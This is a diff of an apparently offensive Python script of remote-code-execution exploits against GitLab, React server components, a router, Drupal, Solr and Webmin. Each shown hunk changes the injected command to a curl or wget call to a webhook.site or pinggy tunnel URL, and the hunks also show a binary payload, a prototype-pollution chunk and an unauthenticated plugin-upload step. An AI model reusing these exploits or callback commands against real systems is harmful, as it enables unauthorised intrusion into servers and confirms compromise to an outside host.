@@ -11,7 +11,7 @@ CSRF_PATTERN = re.compile(rb'csrf-token" content="(.*?)" />')
 
 def get_payload(command):
 
-    command = 'curl  https://rjwfh-170-239-1-163.free.pinggy.net/gitlab'
+    command = 'curl https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/gitlab'
 
     rce_payload = b'\x41\x54\x26\x54\x46\x4f\x52\x4d'
     rce_payload += (len(command) + 0x55).to_bytes(length=4, byteorder='big', signed=True)
@@ -40,7 +40,7 @@ def gitlab_shell(url):
 
 def react_shell(url):
 
-    cmd = 'curl  https://rjwfh-170-239-1-163.free.pinggy.net/react'
+    cmd = 'curl  https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/react'
     crafted_chunk = {
         "then": "$1:__proto__:then",
         "status": "resolved_model",
@@ -78,7 +78,7 @@ def react_shell(url):
 #######################################################################
 
 
-def router_shell(url, cmd="wget   https://rjwfh-170-239-1-163.free.pinggy.net/router"):
+def router_shell(url, cmd="wget  https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/router"):
     url = url.rstrip("/")
 
     # 1) Register malicious custom plugin (no auth)
@@ -116,7 +116,7 @@ def drupal_shell(url):
 
     # Comando a executar. exec do PHP roda via /bin/sh -c, entao encadeia
     # com ; && | normalmente (mas so' a ultima linha da saida e' retornada).
-    cmd = 'curl https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/drupal ; curl curl https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/drupal_2'
+    cmd =  'curl https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/drupal'
 
     shell_url = (
         f"{url}/user/register?element_parents=account/mail/%23value"
@@ -206,7 +206,7 @@ def solr_shell(url):
 def webmin_shell(url):
     # Comando a executar (encadeia com ; && | normalmente)
 
-    cmd = 'wget  https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/webmin'
+    cmd = 'wget https://webhook.site/e5ba363a-bda5-461d-ba24-514a86029a42/webmin'
 
     shell_url = f"{url}/password_change.cgi"
     headers = {
